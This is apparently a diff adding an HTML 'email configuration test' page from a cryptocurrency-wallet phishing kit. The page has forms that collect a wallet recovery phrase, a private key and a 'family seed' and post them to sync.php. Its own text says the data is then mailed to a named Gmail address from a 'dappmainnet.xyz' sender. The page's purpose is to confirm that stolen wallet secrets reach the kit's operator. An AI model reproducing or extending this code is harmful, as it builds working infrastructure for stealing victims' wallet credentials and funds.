@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Email Configuration Test - Web Interface</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            max-width: 900px;
+            margin: 50px auto;
+            padding: 20px;
+            background: #f5f5f5;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        h1 {
+            color: #333;
+            border-bottom: 3px solid #741ff5;
+            padding-bottom: 10px;
+        }
+        .test-section {
+            margin: 20px 0;
+            padding: 15px;
+            background: #f9f9f9;
+            border-left: 4px solid #741ff5;
+            border-radius: 4px;
+        }
+        .form-group {
+            margin: 15px 0;
+        }
+        label {
+            display: block;
+            font-weight: bold;
+            margin-bottom: 5px;
+            color: #333;
+        }
+        input, textarea {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        button {
+            background: #741ff5;
+            color: white;
+            padding: 12px 30px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+            margin: 10px 5px 10px 0;
+        }
+        button:hover {
+            background: #5a0fb8;
+        }
+        .result {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 4px;
+            display: none;
+        }
+        .result.success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+            display: block;
+        }
+        .result.error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+            display: block;
+        }
+        .config-info {
+            background: #e7f3ff;
+            border: 1px solid #b3d9ff;
+            padding: 15px;
+            border-radius: 4px;
+            margin-bottom: 20px;
+        }
+        .config-info strong {
+            color: #004085;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔧 Email Configuration Test - Web Interface</h1>
+        
+        <div class="config-info">
+            <strong>✓ Configuration Details:</strong><br>
+            <strong>From:</strong> noreply@dappmainnet.xyz<br>
+            <strong>To:</strong> allenvon974@gmail.com<br>
+            <strong>Method:</strong> PHP mail() function (Hostcreed server)<br>
+            <strong>Status:</strong> Ready for Testing
+        </div>
+
+        <div class="test-section">
+            <h2>📝 Test 1: Phrase Submission</h2>
+            <p>Simulate a wallet phrase submission and verify email is sent.</p>
+            <form id="phraseForm">
+                <div class="form-group">
+                    <label for="wallet1">Wallet Address:</label>
+                    <input type="text" id="wallet1" name="wallet" placeholder="0x742d35Cc6634C0532925a3b844Bc4e7595f0bEb" required>
+                </div>
+                <div class="form-group">
+                    <label for="phrase">Wallet Phrase:</label>
+                    <textarea id="phrase" name="phrase" placeholder="abandon ability able about above absence absolute abuse access accident account accuse" required></textarea>
+                </div>
+                <button type="submit">Test Phrase Submission</button>
+            </form>
+            <div id="phraseResult" class="result"></div>
+        </div>
+
+        <div class="test-section">
+            <h2>🔑 Test 2: Private Key Submission</h2>
+            <p>Simulate a private key submission and verify email is sent.</p>
+            <form id="keyForm">
+                <div class="form-group">
+                    <label for="wallet2">Wallet Address:</label>
+                    <input type="text" id="wallet2" name="wallet" placeholder="0x742d35Cc6634C0532925a3b844Bc4e7595f0bEb" required>
+                </div>
+                <div class="form-group">
+                    <label for="privatekey">Private Key:</label>
+                    <textarea id="privatekey" name="privatekeyval" placeholder="0x123456..." required></textarea>
+                </div>
+                <button type="submit">Test Private Key Submission</button>
+            </form>
+            <div id="keyResult" class="result"></div>
+        </div>
+
+        <div class="test-section">
+            <h2>🌱 Test 3: Family Seed Submission</h2>
+            <p>Simulate a family seed submission and verify email is sent.</p>
+            <form id="seedForm">
+                <div class="form-group">
+                    <label for="wallet3">Wallet Address:</label>
+                    <input type="text" id="wallet3" name="wallet" placeholder="0x742d35Cc6634C0532925a3b844Bc4e7595f0bEb" required>
+                </div>
+                <div class="form-group">
+                    <label for="familyseed">Family Seed:</label>
+                    <textarea id="familyseed" name="familyseed" placeholder="SEED0000000000000000000000000000" required></textarea>
+                </div>
+                <button type="submit">Test Family Seed Submission</button>
+            </form>
+            <div id="seedResult" class="result"></div>
+        </div>
+
+        <div style="text-align: center; margin-top: 30px; padding-top: 20px; border-top: 1px solid #ddd;">
+            <p><strong>All tests will send data to:</strong> allenvon974@gmail.com</p>
+            <p><em>Check your email inbox to verify the messages were received.</em></p>
+        </div>
+    </div>
+
+    <script>
+        // Test 1: Phrase Form
+        document.getElementById('phraseForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const resultDiv = document.getElementById('phraseResult');
+            resultDiv.className = 'result';
+            resultDiv.textContent = 'Sending test email...';
+            
+            const formData = new FormData(e.target);
+            
+            try {
+                const response = await fetch('sync.php', {
+                    method: 'POST',
+                    body: formData
+                });
+                const text = await response.text();
+                
+                if (text.includes('yes')) {
+                    resultDiv.className = 'result success';
+                    resultDiv.innerHTML = '<strong>✓ SUCCESS!</strong><br>Phrase test email has been sent to allenvon974@gmail.com<br>Check your email inbox to verify.';
+                } else {
+                    resultDiv.className = 'result error';
+                    resultDiv.innerHTML = '<strong>✗ FAILED</strong><br>The email could not be sent. Response: ' + text;
+                }
+            } catch (error) {
+                resultDiv.className = 'result error';
+                resultDiv.innerHTML = '<strong>✗ ERROR</strong><br>' + error.message;
+            }
+        });
+
+        // Test 2: Private Key Form
+        document.getElementById('keyForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const resultDiv = document.getElementById('keyResult');
+            resultDiv.className = 'result';
+            resultDiv.textContent = 'Sending test email...';
+            
+            const formData = new FormData(e.target);
+            
+            try {
+                const response = await fetch('sync.php', {
+                    method: 'POST',
+                    body: formData
+                });
+                const text = await response.text();
+                
+                if (text.includes('yes')) {
+                    resultDiv.className = 'result success';
+                    resultDiv.innerHTML = '<strong>✓ SUCCESS!</strong><br>Private Key test email has been sent to allenvon974@gmail.com<br>Check your email inbox to verify.';
+                } else {
+                    resultDiv.className = 'result error';
+                    resultDiv.innerHTML = '<strong>✗ FAILED</strong><br>The email could not be sent. Response: ' + text;
+                }
+            } catch (error) {
+                resultDiv.className = 'result error';
+                resultDiv.innerHTML = '<strong>✗ ERROR</strong><br>' + error.message;
+            }
+        });
+
+        // Test 3: Family Seed Form
+        document.getElementById('seedForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const resultDiv = document.getElementById('seedResult');
+            resultDiv.className = 'result';
+            resultDiv.textContent = 'Sending test email...';
+            
+            const formData = new FormData(e.target);
+            
+            try {
+                const response = await fetch('sync.php', {
+                    method: 'POST',
+                    body: formData
+                });
+                const text = await response.text();
+                
+                if (text.includes('yes')) {
+                    resultDiv.className = 'result success';
+                    resultDiv.innerHTML = '<strong>✓ SUCCESS!</strong><br>Family Seed test email has been sent to allenvon974@gmail.com<br>Check your email inbox to verify.';
+                } else {
+                    resultDiv.className = 'result error';
+                    resultDiv.innerHTML = '<strong>✗ FAILED</strong><br>The email could not be sent. Response: ' + text;
+                }
+            } catch (error) {
+                resultDiv.className = 'result error';
+                resultDiv.innerHTML = '<strong>✗ ERROR</strong><br>' + error.message;
+            }
+        });
+    </script>
+</body>
+</html>
